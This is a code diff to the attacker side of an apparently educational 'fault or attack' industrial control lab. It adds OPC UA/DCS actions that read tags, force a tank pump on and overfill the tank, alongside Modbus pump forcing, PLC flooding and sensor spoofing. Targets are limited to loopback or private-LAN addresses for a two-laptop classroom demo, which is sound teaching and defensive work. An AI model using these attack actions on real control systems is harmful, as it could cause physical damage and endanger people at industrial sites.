@@ -2,13 +2,16 @@
 
 Two-laptop demo (same Wi-Fi):
     Control laptop:  python "FAULT OR ATTACK.py" --admin --modbus        (add --rig for the live rig)
+                 or  python "FAULT OR ATTACK.py" --dcs --opcua-host 0.0.0.0   plus   --admin --opcua   (the DCS path)
     Hacker laptop:   python "FAULT OR ATTACK.py" --hacker 192.168.1.50   (the control laptop's Wi-Fi IP)
 
 One laptop (practice): start the console, then  python "FAULT OR ATTACK.py" --hacker   (targets 127.0.0.1).
 
 What it can do:
-    Recon   find which control systems answer, and read the tank PLC (Modbus has no login)
+    Recon   find which control systems answer, read the tank PLC (Modbus has no login) and the DCS tags
     Modbus  force the pump ON, overfill the tank, flood the PLC   (needs the control laptop on --modbus)
+    DCS     force the pump ON or overfill through the DCS        (needs the control laptop running --dcs;
+                                                                  OPC UA actions need: python -m pip install asyncua)
     Rig     send a spoofed sensor reading                         (needs the control laptop on --rig)
 
 Safety: the target must be this laptop (127.x.x.x) or a private-LAN address (your own Wi-Fi). Public internet
@@ -20,15 +23,21 @@ from __future__ import annotations
 
 import http.client
 import json
+import socket
+import time
 
 from .modbus import protocol as mb
 from .modbus.attacker import _flood, _is_loopback, allowed_target
 from .modbus.lab import LOOPBACK_ATTACKER
+from .opcua import DEFAULT_PORT as OPCUA_PORT, default_url
 
 MODBUS_PORT = 5020
 DECOY_PORT = 5021
 RIG_PORT = 8810
-ACTIONS = ("probe", "read", "pump-on", "pump-off", "overfill", "reset-fill", "flood", "spoof", "auto")
+ACTIONS = ("probe", "read", "pump-on", "pump-off", "overfill", "reset-fill", "flood",
+           "dcs-read", "dcs-pump-on", "dcs-pump-off", "dcs-overfill", "dcs-reset-fill", "spoof", "auto")
+DCS_ACTIONS = {"dcs-read": "browse", "dcs-pump-on": "pump-on", "dcs-pump-off": "pump-off",
+               "dcs-overfill": "overfill", "dcs-reset-fill": "reset-fill"}
 
 
 def _source_for(host: str) -> str | None:
@@ -65,17 +74,27 @@ def _rig_up(host: str, port: int) -> bool:
         return False
 
 
+def _dcs_up(host: str, port: int) -> bool:
+    """Something listens on the OPC UA port (a plain TCP check: needs no OPC UA library)."""
+    try:
+        with socket.create_connection((host, port), timeout=1.5):
+            return True
+    except OSError:
+        return False
+
+
 def probe(host: str, say=print, modbus_port: int = MODBUS_PORT, decoy_port: int | None = None,
-          rig_port: int = RIG_PORT) -> dict:
+          rig_port: int = RIG_PORT, opcua_port: int = OPCUA_PORT) -> dict:
     _check(host)
     if decoy_port is None:
         decoy_port = modbus_port + 1
     src = _source_for(host)
     say(f"Looking for control systems on {host} ...")
     found = {"modbus": _modbus_up(host, modbus_port, src), "decoy": _modbus_up(host, decoy_port, src),
-             "rig": _rig_up(host, rig_port)}
+             "dcs": _dcs_up(host, opcua_port), "rig": _rig_up(host, rig_port)}
     say(f"  tank PLC (Modbus {modbus_port}): {'FOUND, no login needed' if found['modbus'] else 'no answer'}")
     say(f"  decoy PLC (Modbus {decoy_port}): {'answered (contacting it tips off the console)' if found['decoy'] else 'no answer'}")
+    say(f"  DCS (OPC UA {opcua_port}):     {'FOUND: try 3) to read its tags' if found['dcs'] else 'no answer'}")
     say(f"  rig link (HTTP {rig_port}):     {'FOUND' if found['rig'] else 'no answer'}")
     if not any(found.values()):
         say("Nothing answered. Check the control laptop is running and on the same Wi-Fi, and the IP is right.")
@@ -119,6 +138,12 @@ def flood(host: str, port: int, seconds: float = 20.0, say=print) -> None:
     _flood(host, port, _source_for(host), seconds, say)
 
 
+def dcs(action: str, host: str, opcua_port: int = OPCUA_PORT, level: float = 98.0, say=print) -> None:
+    """An attack through the DCS over OPC UA (see opcua/attacker.py): read its tags, force the pump, overfill."""
+    from .opcua.attacker import run
+    run(DCS_ACTIONS.get(action, action), default_url(host, opcua_port), level=level, say=say)
+
+
 def spoof_rig(host: str, level: float = 20.0, rig_port: int = RIG_PORT, say=print) -> None:
     """Send a fake sensor reading to the rig link, pretending the tank is at `level`."""
     src = _source_for(host)
@@ -137,31 +162,42 @@ def spoof_rig(host: str, level: float = 20.0, rig_port: int = RIG_PORT, say=prin
 
 
 def auto_demo(host: str, say=print, modbus_port: int = MODBUS_PORT, rig_port: int = RIG_PORT,
-              hold: float = 15.0) -> None:
+              hold: float = 15.0, opcua_port: int = OPCUA_PORT) -> None:
     say("=== Automatic attack demo ===")
-    found = probe(host, say, modbus_port=modbus_port, rig_port=rig_port)
+    found = probe(host, say, modbus_port=modbus_port, rig_port=rig_port, opcua_port=opcua_port)
     if found["modbus"]:
-        say("\n1) Read the plant:")
+        say("\nModbus: read the plant:")
         read_plc(host, modbus_port, say)
-        say("\n2) Force the pump on and hold it:")
+        say("\nModbus: force the pump on and hold it:")
         set_pump(host, modbus_port, True, say)
-        import time
         time.sleep(hold)
         set_pump(host, modbus_port, False, say)
+    if found["dcs"]:
+        try:
+            say("\nDCS: read its tags:")
+            dcs("dcs-read", host, opcua_port, say=say)
+            say("\nDCS: force the pump on through the DCS and hold it:")
+            dcs("dcs-pump-on", host, opcua_port, say=say)
+            time.sleep(hold)
+            dcs("dcs-pump-off", host, opcua_port, say=say)
+        except (OSError, RuntimeError, ValueError) as e:
+            say(f"  DCS step skipped: {e}")
     if found["rig"]:
-        say("\n3) Spoof a sensor reading on the rig link:")
+        say("\nRig: spoof a sensor reading on the rig link:")
         spoof_rig(host, 20.0, rig_port, say)
     say("\nWatch the control laptop: it should be showing ATTACK.")
 
 
 def do(action: str, host: str, say=print, modbus_port: int = MODBUS_PORT, decoy_port: int | None = None,
-       rig_port: int = RIG_PORT, level: float = 98.0, seconds: float = 20.0) -> None:
+       rig_port: int = RIG_PORT, level: float = 98.0, seconds: float = 20.0, opcua_port: int = OPCUA_PORT) -> None:
     """Run one action and return. Used by the menu, by --hacker ... --do, and by the tests."""
     _check(host)
     if decoy_port is None:
         decoy_port = modbus_port + 1
     if action == "probe":
-        probe(host, say, modbus_port, decoy_port, rig_port)
+        probe(host, say, modbus_port, decoy_port, rig_port, opcua_port)
+    elif action in DCS_ACTIONS:
+        dcs(action, host, opcua_port, level, say)
     elif action == "read":
         read_plc(host, modbus_port, say)
     elif action == "pump-on":
@@ -177,7 +213,7 @@ def do(action: str, host: str, say=print, modbus_port: int = MODBUS_PORT, decoy_
     elif action == "spoof":
         spoof_rig(host, min(level, 25.0), rig_port, say)
     elif action == "auto":
-        auto_demo(host, say, modbus_port, rig_port)
+        auto_demo(host, say, modbus_port, rig_port, opcua_port=opcua_port)
     else:
         raise ValueError(f"Unknown action {action!r}. Choose from {list(ACTIONS)}")
 
@@ -189,29 +225,37 @@ _MENU = """
 
  Recon
    1) Find the control systems (scan)
-   2) Read the tank PLC
+   2) Read the tank PLC (Modbus)
+   3) Read the DCS tags (OPC UA)
 
  Modbus attacks (control laptop on --modbus)
-   3) Force the pump ON
-   4) Release the pump
-   5) Overfill the tank (setpoint 98%)
-   6) Put the setpoint back
-   7) Flood the PLC (20 s)
+   4) Force the pump ON
+   5) Release the pump
+   6) Overfill the tank (setpoint 98%)
+   7) Put the setpoint back
+   8) Flood the PLC (20 s)
+
+ DCS attacks over OPC UA (control laptop running --dcs)
+   9) Force the pump ON through the DCS
+  10) Release the pump
+  11) Overfill the tank (setpoint 98%)
+  12) Put the setpoint back
 
  Rig attack (control laptop on --rig)
-   8) Send a spoofed sensor reading
+  13) Send a spoofed sensor reading
 
-   9) Run the whole attack demo
+  14) Run the whole attack demo
    0) Quit
 ===========================================
 Choose: """
 
-_CHOICES = {"1": "probe", "2": "read", "3": "pump-on", "4": "pump-off", "5": "overfill",
-            "6": "reset-fill", "7": "flood", "8": "spoof", "9": "auto"}
+_CHOICES = {"1": "probe", "2": "read", "3": "dcs-read", "4": "pump-on", "5": "pump-off", "6": "overfill",
+            "7": "reset-fill", "8": "flood", "9": "dcs-pump-on", "10": "dcs-pump-off", "11": "dcs-overfill",
+            "12": "dcs-reset-fill", "13": "spoof", "14": "auto"}
 
 
 def menu(host: str = "127.0.0.1", say=print, ask=input, modbus_port: int = MODBUS_PORT,
-         decoy_port: int | None = None, rig_port: int = RIG_PORT) -> None:
+         decoy_port: int | None = None, rig_port: int = RIG_PORT, opcua_port: int = OPCUA_PORT) -> None:
     _check(host)
     if decoy_port is None:
         decoy_port = modbus_port + 1
@@ -231,6 +275,6 @@ def menu(host: str = "127.0.0.1", say=print, ask=input, modbus_port: int = MODBU
             say("  Pick a number from the menu.")
             continue
         try:
-            do(action, host, say, modbus_port, decoy_port, rig_port)
-        except (OSError, ValueError) as e:
+            do(action, host, say, modbus_port, decoy_port, rig_port, opcua_port=opcua_port)
+        except (OSError, ValueError, RuntimeError) as e:
             say(f"  That didn't work: {e}")
